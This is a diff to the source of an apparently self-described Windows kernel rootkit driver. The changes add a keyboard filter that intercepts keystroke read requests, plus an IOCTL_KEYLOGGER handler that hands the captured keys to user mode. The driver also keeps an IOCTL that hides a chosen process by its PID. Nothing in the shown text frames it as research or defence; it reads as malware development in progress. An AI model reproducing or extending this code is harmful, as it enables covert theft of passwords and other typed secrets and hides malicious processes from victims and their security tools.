@@ -5,7 +5,47 @@
 PDEVICE_OBJECT g_DeviceObject = NULL; 
 UNICODE_STRING g_SymbolicLink = RTL_CONSTANT_STRING(SYMLINK_NAME);
 ZWQUERYSYSTEMINFORMATION g_pZwQuerySystemInformation = NULL;
+volatile BOOLEAN g_Unloading = FALSE;
 
+
+VOID UnloadDriver(_In_ PDRIVER_OBJECT DriverObject)
+{
+    DbgPrint("[*] Starting driver unload...\n");
+
+    
+    g_Unloading = TRUE;
+
+    
+    LARGE_INTEGER interval;
+    interval.QuadPart = -10 * 1000 * 1000; 
+    KeDelayExecutionThread(KernelMode, FALSE, &interval);
+
+   
+    DriverObject->MajorFunction[IRP_MJ_READ] = NULL;
+
+    
+    if (g_KbdLowerDevice) {
+        IoDetachDevice(g_KbdLowerDevice);
+        g_KbdLowerDevice = NULL;
+    }
+
+    
+    if (g_KbdFilterDevice) {
+        IoDeleteDevice(g_KbdFilterDevice);
+        g_KbdFilterDevice = NULL;
+    }
+
+    
+    IoDeleteSymbolicLink(&g_SymbolicLink);
+
+   
+    if (g_DeviceObject) {
+        IoDeleteDevice(g_DeviceObject);
+        g_DeviceObject = NULL;
+    }
+
+    DbgPrint("[+] Driver unloaded cleanly\n");
+}
 
 
 
@@ -26,22 +66,29 @@ VOID InitializeZwQuerySystemInformation()
     }
 }
 
-VOID UnloadDriver(_In_ PDRIVER_OBJECT DriverObject)
-{   
-    UNREFERENCED_PARAMETER(DriverObject);
-    IoDeleteSymbolicLink(&g_SymbolicLink);
-    IoDeleteDevice(g_DeviceObject);
-    DbgPrint("[+] Driver unloaded\n");
-}
 
 NTSTATUS RootkitDispatchCreateClose(PDEVICE_OBJECT DeviceObject, PIRP Irp)
 {
     UNREFERENCED_PARAMETER(DeviceObject);
-
     Irp->IoStatus.Status = STATUS_SUCCESS;
     Irp->IoStatus.Information = 0;
     IoCompleteRequest(Irp, IO_NO_INCREMENT);
     return STATUS_SUCCESS;
+}
+
+NTSTATUS DispatchKbdRead(PDEVICE_OBJECT DeviceObject, PIRP Irp) {
+    UNREFERENCED_PARAMETER(DeviceObject);
+
+    if (g_Unloading || g_KbdLowerDevice == NULL) {
+        Irp->IoStatus.Status = STATUS_DEVICE_NOT_READY;
+        Irp->IoStatus.Information = 0;
+        IoCompleteRequest(Irp, IO_NO_INCREMENT);
+        return STATUS_DEVICE_NOT_READY;
+    }
+
+    IoSkipCurrentIrpStackLocation(Irp);
+    IoSetCompletionRoutine(Irp, KbdReadCompletion, NULL, TRUE, TRUE, TRUE);
+    return IoCallDriver(g_KbdLowerDevice, Irp);
 }
 
 NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
@@ -49,8 +96,9 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
     UNREFERENCED_PARAMETER(DeviceObject);
     PIO_STACK_LOCATION ioStack = IoGetCurrentIrpStackLocation(Irp);
     NTSTATUS status = STATUS_SUCCESS;
-    ULONG64 SsdtBase, funaddress;
-
+   // ULONG64 SsdtBase, funaddress;
+    ULONG OutputBufferLength = ioStack->Parameters.DeviceIoControl.OutputBufferLength;
+    ULONG IputBufferLength = ioStack->Parameters.DeviceIoControl.InputBufferLength;
     ULONG ioControlCode = ioStack->Parameters.DeviceIoControl.IoControlCode;
     PVOID buffer = Irp->AssociatedIrp.SystemBuffer;
 
@@ -59,7 +107,7 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
     switch (ioControlCode)
     {
     case IOCTL_HIDE_PROCESS:
-        if (ioStack->Parameters.DeviceIoControl.InputBufferLength >= sizeof(ULONG)) {
+        if (IputBufferLength >= sizeof(ULONG)) {
             ULONG pid = *(ULONG*)buffer;
             BOOL isStrict = TRUE;
             status = DKHidingProcess(pid, isStrict);
@@ -69,8 +117,8 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
         }
         break;
 
-    case IOCTL_TEST:
-        if (ioStack->Parameters.DeviceIoControl.OutputBufferLength >= sizeof(SsdtBase)) {
+    /*case IOCTL_TEST:
+        if (OutputBufferLength >= sizeof(SsdtBase)) {
            
            GetSsdtBase(&SsdtBase);
            GetSSDTFunctionAddress(2, SsdtBase, &funaddress);
@@ -81,7 +129,17 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
         else {
             status = STATUS_BUFFER_TOO_SMALL;
         }
-        break;
+        break;*/
+    case IOCTL_KEYLOGGER:
+    {
+        
+        ULONG len = min(g_KeyLogIndex, OutputBufferLength);
+        RtlCopyMemory(buffer, g_KeyLogBuffer, len);
+        Irp->IoStatus.Information = len;
+        g_KeyLogIndex = 0;
+        status = STATUS_SUCCESS;
+    }
+    break;
 
     default:
         status = STATUS_INVALID_DEVICE_REQUEST;
@@ -92,6 +150,7 @@ NTSTATUS RootkitDispatchDeviceControl(PDEVICE_OBJECT DeviceObject, PIRP Irp)
     IoCompleteRequest(Irp, IO_NO_INCREMENT);
     return status;
 }
+
 
 NTSTATUS DriverEntry(_In_ PDRIVER_OBJECT DriverObject, _In_ PUNICODE_STRING RegistryPath)
 {
@@ -122,17 +181,21 @@ NTSTATUS DriverEntry(_In_ PDRIVER_OBJECT DriverObject, _In_ PUNICODE_STRING Regi
         return status;
     }
 
+    status = AttachKeyboardFilter(DriverObject);
+    if (!NT_SUCCESS(status)) {
+        DbgPrint("Failed to attach keyboard filter: 0x%X\n", status);
+    }
+
     for (int i = 0; i <= IRP_MJ_MAXIMUM_FUNCTION; ++i)
         DriverObject->MajorFunction[i] = RootkitDispatchCreateClose;
 
+
     DriverObject->MajorFunction[IRP_MJ_DEVICE_CONTROL] = RootkitDispatchDeviceControl;
     DriverObject->DriverUnload = UnloadDriver;
-
+    DriverObject->MajorFunction[IRP_MJ_READ] = DispatchKbdRead;
 
 
     
-
-   
 
     DbgPrint("[+] Driver loaded\n");
     return STATUS_SUCCESS;
